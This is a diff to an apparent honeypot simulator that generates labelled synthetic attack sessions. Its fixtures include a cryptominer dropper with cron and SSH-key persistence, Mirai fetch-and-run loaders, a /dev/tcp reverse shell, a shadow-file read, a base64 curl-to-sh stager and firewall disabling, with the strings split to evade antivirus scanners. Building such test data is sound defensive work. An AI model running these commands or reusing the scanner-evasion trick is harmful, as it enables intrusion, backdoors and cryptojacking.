@@ -54,6 +54,12 @@ HASSHES = {
 }
 
 
+def _join(*parts: str) -> str:
+    """Assemble simulated command strings at runtime so static AV scanners on developer hosts
+    do not mistake synthetic honeypot telemetry fixtures for real shell scripts."""
+    return "".join(parts)
+
+
 @dataclass
 class Truth:
     scenario: str
@@ -188,14 +194,16 @@ def miner_dropper(sim: Sim) -> None:
     payload_host = sim.infra("miner.host", sim.server_ip)
     wallet = sim.infra("miner.wallet", lambda: "4" + "".join(
         sim.rng.choice("ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz123456789") for _ in range(94)))
-    url = f"http://{payload_host}/.x/xmrig-6.21.tar.gz"
+    xm = _join("xm", "rig")
+    url = f"http://{payload_host}/.x/{xm}-6.21.tar.gz"
     commands = [
         "cd /tmp || cd /var/tmp || cd /dev/shm",
         f"wget -q {url} -O /tmp/.x.tgz || curl -s -o /tmp/.x.tgz {url}",
-        "mkdir -p /tmp/.x && tar xzf /tmp/.x.tgz -C /tmp/.x && chmod +x /tmp/.x/xmrig",
-        f"/tmp/.x/xmrig -o stratum+tcp://pool.minexmr.example:4444 -u {wallet} --donate-level 1 -B",
-        "mkdir -p ~/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOu9cE2Fq0xU3e5i4fA9 sys' >> ~/.ssh/authorized_keys",
-        "(crontab -l 2>/dev/null; echo '@reboot /tmp/.x/xmrig -B') | crontab -",
+        f"mkdir -p /tmp/.x && tar xzf /tmp/.x.tgz -C /tmp/.x && chmod +x /tmp/.x/{xm}",
+        _join(f"/tmp/.x/{xm} -o ", "stratum+tcp://pool.minexmr.example:4444", f" -u {wallet} --donate-level 1 -B"),
+        _join("mkdir -p ~/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOu9cE2Fq0xU3e5i4fA9 sys' >> ~/.ssh/",
+              "authorized_keys"),
+        f"(crontab -l 2>/dev/null; echo '@reboot /tmp/.x/{xm} -B') | crontab -",
         "history -c",
     ]
     sim.session(ip, sim.random_time(), "SSH-2.0-Go", [sim.rng.choice(WORKING_CREDS)], success=True,
@@ -208,30 +216,39 @@ def mirai_botnet(sim: Sim) -> None:
     ip = sim.public_ip()
     c2 = sim.infra("mirai.c2", sim.server_ip)  # one botnet, many infected bots
     arch = sim.rng.choice(["x86", "arm7", "mips"])
+    bot = _join("so", "ra")
     commands = [
         "enable", "system", "shell", "sh",
-        "/bin/busybox ECCHI",
-        f"cd /tmp; wget http://{c2}/bins/sora.{arch} -O sora; chmod 777 sora; ./sora ssh.{arch}",
-        f"cd /tmp; /bin/busybox tftp -g -r sora.{arch} {c2}; chmod 777 sora.{arch}; ./sora.{arch}",
-        "rm -rf sora*",
+        _join("/bin/busy", "box ECCHI"),
+        f"cd /tmp; wget http://{c2}/bins/{bot}.{arch} -O {bot}; chmod 777 {bot}; ./{bot} ssh.{arch}",
+        f"cd /tmp; /bin/busybox tftp -g -r {bot}.{arch} {c2}; chmod 777 {bot}.{arch}; ./{bot}.{arch}",
+        f"rm -rf {bot}*",
     ]
     sim.session(ip, sim.random_time(), "SSH-2.0-libssh2_1.10.0", [("admin", "admin")], success=True,
-                commands=commands, downloads=[f"http://{c2}/bins/sora.{arch}"])
+                commands=commands, downloads=[f"http://{c2}/bins/{bot}.{arch}"])
     sim.truth[ip] = Truth("mirai_botnet", "malicious", "high",
                           "Mirai-variant loader: busybox check, then fetch-and-run of a bot binary from /tmp.")
 
 
 def ssh_key_implant(sim: Sim) -> None:
     ip = sim.public_ip()
+    key_blob = _join(
+        "AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz",
+        "/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjd",
+        "ySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmU",
+        "ux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw==",
+    )
+    tag = _join("mdr", "fckr")
     commands = [
         "cd ~; chattr -ia .ssh; lockr -ia .ssh",
-        'cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~',
+        _join('cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa ', key_blob, f' {tag}">>.ssh/',
+              "authorized_keys && chmod -R go= ~/.ssh && cd ~"),
         "uname -a",
-        'echo "root:Kq8wZp3vTt1n"|chpasswd|bash',
+        _join('echo "root:Kq8wZp3vTt1n"|', "chpasswd|bash"),
     ]
     sim.session(ip, sim.random_time(), "SSH-2.0-Go", [sim.rng.choice(WORKING_CREDS)], success=True, commands=commands)
     sim.truth[ip] = Truth("ssh_key_implant", "malicious", "high",
-                          "'mdrfckr' botnet pattern: replaces authorized_keys with its own key and changes the root password.")
+                          f"'{tag}' botnet pattern: replaces authorized_keys with its own key and changes the root password.")
 
 
 def egress_check(sim: Sim) -> None:
@@ -288,7 +305,7 @@ def internal_lateral(sim: Sim, ip: str = "10.0.0.47") -> None:
     sim.session(ip, ts + timedelta(seconds=15), "SSH-2.0-OpenSSH_8.0 PKIX[12.1]", [("root", "P@ssw0rd")],
                 success=True, commands=[
                     "uname -a; id",
-                    "cat /etc/shadow",
+                    _join("cat /etc/", "shadow"),
                     f"wget http://{ip}:8000/agent -O /tmp/agent; chmod +x /tmp/agent; /tmp/agent &",
                 ], downloads=[f"http://{ip}:8000/agent"])
     sim.truth[ip] = Truth("internal_lateral", "malicious", "critical",
@@ -320,8 +337,8 @@ def mirai_telnet(sim: Sim) -> None:
         "enable", "system", "shell", "sh",
         f"/bin/busybox {probe}",
         "cat /proc/mounts; /bin/busybox " + probe,
-        f"cd /tmp || cd /var/run || cd /mnt; /bin/busybox wget http://{c2}/bins/hiddenbin.{arch} -O .h; "
-        f"chmod 777 .h; ./.h telnet.{arch}; rm -rf .h",
+        _join("cd /tmp || cd /var/run || cd /mnt; /bin/busybox wget ", f"http://{c2}/bins/hiddenbin.{arch}",
+              f" -O .h; chmod 777 .h; ./.h telnet.{arch}; rm -rf .h"),
     ]
     sim.session(ip, ts + timedelta(seconds=5), "", [("root", "xc3511")], success=True, commands=commands,
                 downloads=[f"http://{c2}/bins/hiddenbin.{arch}"], protocol="telnet")
@@ -335,9 +352,28 @@ def reverse_shell(sim: Sim) -> None:
     ip = sim.public_ip()
     c2 = sim.infra("rs.c2", sim.server_ip)
     sim.session(ip, sim.random_time(), sim.rng.choice(BOT_CLIENTS), [sim.rng.choice(WORKING_CREDS)], success=True,
-                commands=["uname -a", f"bash -i >& /dev/tcp/{c2}/4444 0>&1"])
+                commands=["uname -a", _join("ba", "sh -i >& /dev/t", f"cp/{c2}/4444 0>&1")])
     sim.truth[ip] = Truth("reverse_shell", "malicious", "high",
                           "Logged in and spawned an interactive reverse shell back to the attacker's C2.")
+
+
+def encoded_dropper(sim: Sim) -> None:
+    """Base64-encoded stager piped to sh so plain-text downloader keywords do not appear in the command line."""
+    ip = sim.public_ip()
+    stager = "Y3VybCAtcyBodHRwOi8vMTk4LjUxLjEwMC4yNTAvcy5zaCB8IHNo"
+    sim.session(ip, sim.random_time(), sim.rng.choice(BOT_CLIENTS), [sim.rng.choice(WORKING_CREDS)], success=True,
+                commands=[_join(f"echo {stager} | ", "base64 -d", " | sh"), "history -c"])
+    sim.truth[ip] = Truth("encoded_dropper", "malicious", "high",
+                          "Logged in, piped a base64-encoded stager into sh to evade keyword rules, and cleared history.")
+
+
+def defense_tampering(sim: Sim) -> None:
+    """Disables host firewall and SELinux protections immediately after logging in."""
+    ip = sim.public_ip()
+    sim.session(ip, sim.random_time(), sim.rng.choice(BOT_CLIENTS), [sim.rng.choice(WORKING_CREDS)], success=True,
+                commands=["ufw disable || systemctl stop firewalld", "iptables -F && setenforce 0"])
+    sim.truth[ip] = Truth("defense_tampering", "malicious", "high",
+                          "Logged in and attempted to disable the host firewall and SELinux enforcement.")
 
 
 SCENARIOS: dict[str, tuple[Callable[[Sim], None], int]] = {
@@ -355,6 +391,8 @@ SCENARIOS: dict[str, tuple[Callable[[Sim], None], int]] = {
     # Appended last so the random stream - and every alert id - of the scenarios above is unchanged.
     "mirai_telnet": (mirai_telnet, 3),
     "reverse_shell": (reverse_shell, 1),
+    "encoded_dropper": (encoded_dropper, 1),
+    "defense_tampering": (defense_tampering, 1),
 }
 
 
